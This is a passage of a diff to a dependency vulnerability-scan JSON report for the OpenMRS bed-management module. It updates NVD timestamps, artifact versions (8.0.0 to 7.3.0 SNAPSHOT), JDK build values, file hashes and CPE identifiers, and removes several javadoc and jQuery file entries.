@@ -5,19 +5,19 @@
         "dataSource": [
 {
                 "name": "NVD API Last Checked",
-                "timestamp": "2026-10-10T16:18:42Z"
+                "timestamp": "2026-10-12T20:22:54Z"
             }
 ,{
                 "name": "NVD API Last Modified",
-                "timestamp": "2026-10-10T15:16:58Z"
+                "timestamp": "2026-10-12T20:10:00Z"
             }
 ,{
                 "name": "NVD Cache Last Checked",
-                "timestamp": "2026-10-10T16:18:42Z"
+                "timestamp": "2026-10-12T20:22:54Z"
             }
 ,{
                 "name": "NVD Cache Last Modified",
-                "timestamp": "2026-10-10T15:16:58Z"
+                "timestamp": "2026-10-12T20:10:00Z"
             }
         ]
 
@@ -25,7 +25,7 @@
     },
     "projectInfo": {
         "name": "openmrs-module-bedmanagement",
-        "reportDate": "2026-10-10T18:32:43.635785142Z",
+        "reportDate": "2026-10-13T11:00:37.619715863Z",
         "credits": {
             "NVD": "This product uses the NVD API but is not endorsed or certified by the NVD. This report contains data retrieved from the National Vulnerability Database: https://nvd.nist.gov",
             "CISA": "This report may contain data retrieved from the CISA Known Exploited Vulnerability Catalog: https://www.cisa.gov/known-exploited-vulnerabilities-catalog",
@@ -46135,8 +46135,8 @@
             "sha256": "94829adeafca639a26c119bd2899a644e7a9511efdddea1b8ba2f9cf3b5c3418"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-owa-8.0.0-SNAPSHOT.zip: app.js",
-                    "filePath": "\/github\/workspace\/owa\/target\/bedmanagement-owa-8.0.0-SNAPSHOT.zip\/build\/app.js"
+                    "fileName": "bedmanagement-owa-7.3.0-SNAPSHOT.zip: app.js",
+                    "filePath": "\/github\/workspace\/owa\/target\/bedmanagement-owa-7.3.0-SNAPSHOT.zip\/build\/app.js"
 ,"sha256": "94829adeafca639a26c119bd2899a644e7a9511efdddea1b8ba2f9cf3b5c3418",
                     "sha1": "c8d22407973db6a354579b6011846c5ff8c00d38",
                     "md5": "24ee1b2183e541bdbe43db22a05d6dd7"
@@ -60538,11 +60538,11 @@
 
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar"
-,"md5": "581ae9ac0ce74293159a606655042374",
-            "sha1": "d5748916d803b26aea02c2db5990f98d6f6a7003",
-            "sha256": "b35551c3a6bb80fc53eb4a7105f110148c9f29421bf5c47219f6d4dbdd7a443e"            ,"evidenceCollected": {
+            "fileName": "bedmanagement-7.3.0-SNAPSHOT-javadoc.jar",
+            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT-javadoc.jar"
+,"md5": "a06663fb01954b1456904215ce89c49e",
+            "sha1": "264410f306703b106502866507d4c348d9201c01",
+            "sha256": "a7a4ac7b336050aab53f84b58172ce73b57b728e6522959bf81c2a93d38a4921"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -60574,118 +60574,18 @@
                         "confidence": "HIGH",
                         "source": "file",
                         "name": "version",
-                        "value": "8.0.0.snapshot"
+                        "value": "7.3.0.snapshot"
                     }
                 ]
             }
 
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: member-search-index.js",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/member-search-index.js"
-,"md5": "ec5bda89e9b28bc35f6515e19ceacb8d",
-            "sha1": "49881c9136e326211fec3325a2e4b785f807ba75",
-            "sha256": "226e6b8790b876264fe2ea7f1d10cbf91a0f31be48aabf5dbefbd84be875172b"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "member-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/member-search-index.js"
-,"sha256": "226e6b8790b876264fe2ea7f1d10cbf91a0f31be48aabf5dbefbd84be875172b",
-                    "sha1": "49881c9136e326211fec3325a2e4b785f807ba75",
-                    "md5": "ec5bda89e9b28bc35f6515e19ceacb8d"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: package-search-index.js",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/package-search-index.js"
-,"md5": "8bfb3669a928e7106daa4d4480547415",
-            "sha1": "c4d4494582992d49ef13c2520bcd4d9e131c8676",
-            "sha256": "cb692b20c5757f1dc690c10ba2f983bdd446d97e6176ef44b97c449f8abfb593"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "package-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/package-search-index.js"
-,"sha256": "cb692b20c5757f1dc690c10ba2f983bdd446d97e6176ef44b97c449f8abfb593",
-                    "sha1": "c4d4494582992d49ef13c2520bcd4d9e131c8676",
-                    "md5": "8bfb3669a928e7106daa4d4480547415"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: tag-search-index.js",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/tag-search-index.js"
-,"md5": "acda0a4d961a2dbb052cf81694d1c50b",
-            "sha1": "4853e0d2a022b5098359e59d740952ee1e187c04",
-            "sha256": "4394bc27c97d0c9018c2fb763bfc045db14433b160e3c1fec16795d1d1967aaf"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "tag-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/tag-search-index.js"
-,"sha256": "4394bc27c97d0c9018c2fb763bfc045db14433b160e3c1fec16795d1d1967aaf",
-                    "sha1": "4853e0d2a022b5098359e59d740952ee1e187c04",
-                    "md5": "acda0a4d961a2dbb052cf81694d1c50b"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: type-search-index.js",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/type-search-index.js"
-,"md5": "c02ca846576d090e3cfc6f4f5b602f91",
-            "sha1": "ce1c556c4644c838651d4e9b49695d9a678a33ce",
-            "sha256": "bf4e0b90b92fe4032883e485a127808a4488476723d001887eff2b7331333597"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "type-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/type-search-index.js"
-,"sha256": "bf4e0b90b92fe4032883e485a127808a4488476723d001887eff2b7331333597",
-                    "sha1": "ce1c556c4644c838651d4e9b49695d9a678a33ce",
-                    "md5": "c02ca846576d090e3cfc6f4f5b602f91"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT.jar (shaded: org.openmrs.module:bedmanagement-omod:8.0.0-SNAPSHOT)",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT.jar\/META-INF\/maven\/org.openmrs.module\/bedmanagement-omod\/pom.xml"
-,"md5": "d5dbf8d75b2a4122a1d002b019948cd4",
-            "sha1": "16f7f4ee839bab0b51946bda7f7e635c8c48cd25",
-            "sha256": "256576ffa2d772f73fbbda707b28040d6b6a32f9e4874b8dae438b257bdbabeb","description": "OMOD project for bed-management"            ,"evidenceCollected": {
+            "fileName": "bedmanagement-7.3.0-SNAPSHOT.jar (shaded: org.openmrs.module:bedmanagement-omod:7.3.0-SNAPSHOT)",
+            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT.jar\/META-INF\/maven\/org.openmrs.module\/bedmanagement-omod\/pom.xml"
+,"md5": "a434585dacb7dc1456d0f545283d4b4c",
+            "sha1": "142108750f04429ea07920b76875b33f7692f3a9",
+            "sha256": "92cac22629ef884ebcc7309696c8d47de94b9d3ed331789c3e592cdf4f719836","description": "OMOD project for bed-management"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -60752,26 +60652,26 @@
                         "confidence": "HIGHEST",
                         "source": "pom",
                         "name": "version",
-                        "value": "8.0.0-SNAPSHOT"
+                        "value": "7.3.0-SNAPSHOT"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:maven\/org.openmrs.module\/bedmanagement-omod@8.0.0-SNAPSHOT"
+                        "id": "pkg:maven\/org.openmrs.module\/bedmanagement-omod@7.3.0-SNAPSHOT"
 ,"confidence": "HIGH"                    }
             ]                ,"vulnerabilityIds": [
                 {
-                    "id": "cpe:2.3:a:openmrs:openmrs:8.0.0:snapshot:*:*:*:*:*:*"
-,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aopenmrs%3Aopenmrs%3A8.0.0%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
+                    "id": "cpe:2.3:a:openmrs:openmrs:7.3.0:snapshot:*:*:*:*:*:*"
+,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aopenmrs%3Aopenmrs%3A7.3.0%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
             ]
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-8.0.0-SNAPSHOT.jar",
-            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT.jar"
-,"md5": "f63c03ed62d5be8b41483f44434cac7b",
-            "sha1": "9ff4d6eb1fbc033ed9e24881207ed6f10abfe051",
-            "sha256": "7621256e9b9e26995111013a7092612a4bbef045d0cc5f50e437713478f87cdc"            ,"evidenceCollected": {
+            "fileName": "bedmanagement-7.3.0-SNAPSHOT.jar",
+            "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT.jar"
+,"md5": "bf9e7a49b4d49c1d07027f961768a273",
+            "sha1": "1c983ab480e36abe313306c088c9304c5eccf0f0",
+            "sha256": "306cbda3410955bc9c890482f344826c243bc312e99cfc7d553322b5549e3bd1"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -60806,7 +60706,7 @@
                             "confidence": "LOW",
                             "source": "Manifest",
                             "name": "build-jdk-spec",
-                            "value": "21"
+                            "value": "1.8"
                         }
                 ],
                 "productEvidence": [
@@ -60843,7 +60743,7 @@
                             "confidence": "LOW",
                             "source": "Manifest",
                             "name": "build-jdk-spec",
-                            "value": "21"
+                            "value": "1.8"
                     }
                 ],
                 "versionEvidence": [
@@ -60859,32 +60759,32 @@
                         "confidence": "HIGH",
                         "source": "file",
                         "name": "version",
-                        "value": "8.0.0.snapshot"
+                        "value": "7.3.0.snapshot"
                     }
 ,                    {
                         "type": "version",
                         "confidence": "LOW",
                         "source": "Manifest",
                         "name": "build-jdk-spec",
-                        "value": "21"
+                        "value": "1.8"
                     }
 ,                    {
                         "type": "version",
                         "confidence": "MEDIUM",
                         "source": "Manifest",
                         "name": "java-version",
-                        "value": "21"
+                        "value": "8"
                     }
                 ]
             }
 
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar"
-,"md5": "01c60ee763a4ca050d3d9cd95dc2b1df",
-            "sha1": "8bef8beffc16224b00b631c944967a960f2a77df",
-            "sha256": "34b3137aeee7faa9053d9caec68056a8611afa94a549b92c0ff7e7eb136565bf"            ,"evidenceCollected": {
+            "fileName": "bedmanagement-api-7.3.0-SNAPSHOT-javadoc.jar",
+            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-7.3.0-SNAPSHOT-javadoc.jar"
+,"md5": "8f9355016fb840ab81501de9994a600e",
+            "sha1": "46ae17f1b5673c0499337ebfd151b4145d2e3f67",
+            "sha256": "d102ddbf3bc18109737189f4b8cf9cbdba51ecb7e7493cf3ad095f86219622e9"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -60916,278 +60816,57 @@
                         "confidence": "HIGH",
                         "source": "file",
                         "name": "version",
-                        "value": "8.0.0.snapshot"
+                        "value": "7.3.0.snapshot"
                     }
                 ]
             }
 
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: jquery-3.7.1.min.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-3.7.1.min.js"
-,"md5": "2c872dbe60f4ba70fb85356113d8b35e",
-            "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-            "sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a"            ,"relatedDependencies": [
+            "fileName": "bedmanagement-api-7.3.0-SNAPSHOT-javadoc.jar: script.js",
+            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-7.3.0-SNAPSHOT-javadoc.jar\/script.js"
+,"md5": "4a010b8264c9873452f055748133bb29",
+            "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+            "sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: jquery-3.7.1.min.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-3.7.1.min.js"
-,"sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a",
-                    "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-                    "md5": "2c872dbe60f4ba70fb85356113d8b35e"
+                    "fileName": "bedmanagement-7.3.0-SNAPSHOT-javadoc.jar: script.js",
+                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT-javadoc.jar\/script.js"
+,"sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7",
+                    "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+                    "md5": "4a010b8264c9873452f055748133bb29"
                 }
  , {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: jquery-3.7.1.min.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-3.7.1.min.js"
-,"sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a",
-                    "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-                    "md5": "2c872dbe60f4ba70fb85356113d8b35e"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-3.7.1.min.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/script-dir\/jquery-3.7.1.min.js"
-,"sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a",
-                    "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-                    "md5": "2c872dbe60f4ba70fb85356113d8b35e"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-3.7.1.min.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/script-dir\/jquery-3.7.1.min.js"
-,"sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a",
-                    "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-                    "md5": "2c872dbe60f4ba70fb85356113d8b35e"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-3.7.1.min.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/script-dir\/jquery-3.7.1.min.js"
-,"sha256": "fc9a93dd241f6b045cbff0481cf4e1901becd0e12fb45166a8f17f95823f0b1a",
-                    "sha1": "ee48592d1fff952fcf06ce0b666ed4785493afdc",
-                    "md5": "2c872dbe60f4ba70fb85356113d8b35e"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: jquery-ui.min.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-ui.min.js"
-,"md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde",
-            "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-            "sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: jquery-ui.min.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-ui.min.js"
-,"sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567",
-                    "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-                    "md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: jquery-ui.min.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/script-dir\/jquery-ui.min.js"
-,"sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567",
-                    "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-                    "md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-ui.min.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/script-dir\/jquery-ui.min.js"
-,"sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567",
-                    "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-                    "md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-ui.min.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/script-dir\/jquery-ui.min.js"
-,"sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567",
-                    "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-                    "md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "jquery-ui.min.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/script-dir\/jquery-ui.min.js"
-,"sha256": "4c0b2b6513452adf188402da32faea446b326e0a3362eda6fa8603e73594a567",
-                    "sha1": "a3df331b23b1dc7d01d219cf426ff3148da3ac33",
-                    "md5": "ab481ee8cd3ebac4edfcbd2cae5b0dde"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: member-search-index.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/member-search-index.js"
-,"md5": "b28634636e8d750561315760c25bcd26",
-            "sha1": "83b0f7e5bf7dea10296a2e833e843445b6cf63cb",
-            "sha256": "cddf64650aabfdf4dae22f59ec518a91b1a724a0bed29c669b285e420b18933d"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "member-search-index.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/member-search-index.js"
-,"sha256": "cddf64650aabfdf4dae22f59ec518a91b1a724a0bed29c669b285e420b18933d",
-                    "sha1": "83b0f7e5bf7dea10296a2e833e843445b6cf63cb",
-                    "md5": "b28634636e8d750561315760c25bcd26"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: module-search-index.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/module-search-index.js"
-,"md5": "a33da0f469acbd03f77bf407bac505f5",
-            "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-            "sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: module-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/module-search-index.js"
-,"sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18",
-                    "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-                    "md5": "a33da0f469acbd03f77bf407bac505f5"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: module-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/module-search-index.js"
-,"sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18",
-                    "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-                    "md5": "a33da0f469acbd03f77bf407bac505f5"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "module-search-index.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/module-search-index.js"
-,"sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18",
-                    "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-                    "md5": "a33da0f469acbd03f77bf407bac505f5"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "module-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/module-search-index.js"
-,"sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18",
-                    "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-                    "md5": "a33da0f469acbd03f77bf407bac505f5"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "module-search-index.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/module-search-index.js"
-,"sha256": "814a05983e3267d591c7e62b314eb8eb0504eee844c8a70d494f6edbaa0f4f18",
-                    "sha1": "1e996ce630c6e1ada3ea86d7b71dabca0180f8e8",
-                    "md5": "a33da0f469acbd03f77bf407bac505f5"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: package-search-index.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/package-search-index.js"
-,"md5": "681bf70f5b3fd372cc248a3354fed1ab",
-            "sha1": "d188a4b8a2f809181dbe328f71f2b6418b8bb65d",
-            "sha256": "27b1a8d835ac6058faa64e932046b605e61cf45e93a78f7f124b8ce679929f69"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "package-search-index.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/package-search-index.js"
-,"sha256": "27b1a8d835ac6058faa64e932046b605e61cf45e93a78f7f124b8ce679929f69",
-                    "sha1": "d188a4b8a2f809181dbe328f71f2b6418b8bb65d",
-                    "md5": "681bf70f5b3fd372cc248a3354fed1ab"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: script.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/script.js"
-,"md5": "fb0964d2ee5c2076ddbe79bafec7d76d",
-            "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-            "sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: script.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/script.js"
-,"sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b",
-                    "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-                    "md5": "fb0964d2ee5c2076ddbe79bafec7d76d"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: script.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/script.js"
-,"sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b",
-                    "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-                    "md5": "fb0964d2ee5c2076ddbe79bafec7d76d"
+                    "fileName": "bedmanagement-atom-feed-7.3.0-SNAPSHOT-javadoc.jar: script.js",
+                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-7.3.0-SNAPSHOT-javadoc.jar\/script.js"
+,"sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7",
+                    "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+                    "md5": "4a010b8264c9873452f055748133bb29"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "script.js",
                     "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/script.js"
-,"sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b",
-                    "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-                    "md5": "fb0964d2ee5c2076ddbe79bafec7d76d"
+,"sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7",
+                    "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+                    "md5": "4a010b8264c9873452f055748133bb29"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "script.js",
                     "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/script.js"
-,"sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b",
-                    "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-                    "md5": "fb0964d2ee5c2076ddbe79bafec7d76d"
+,"sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7",
+                    "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+                    "md5": "4a010b8264c9873452f055748133bb29"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "script.js",
                     "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/script.js"
-,"sha256": "48e5c04d5ae481e9417f76ce4b64532e2c1040ec0470552007846337be17110b",
-                    "sha1": "ecd203eaed76edd0f3250781f992e69d077f844e",
-                    "md5": "fb0964d2ee5c2076ddbe79bafec7d76d"
+,"sha256": "506393161b692568f588d68beaecf9ad5d33f147abad909d9cde12918dbce7b7",
+                    "sha1": "58e5151d49209a2e12b988e84e9a74b781c68a2e",
+                    "md5": "4a010b8264c9873452f055748133bb29"
                 }
             ]
             ,"evidenceCollected": {
@@ -61201,203 +60880,39 @@
 
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: search-page.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/search-page.js"
-,"md5": "b99594c9ff2808dc809d261be5629172",
-            "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
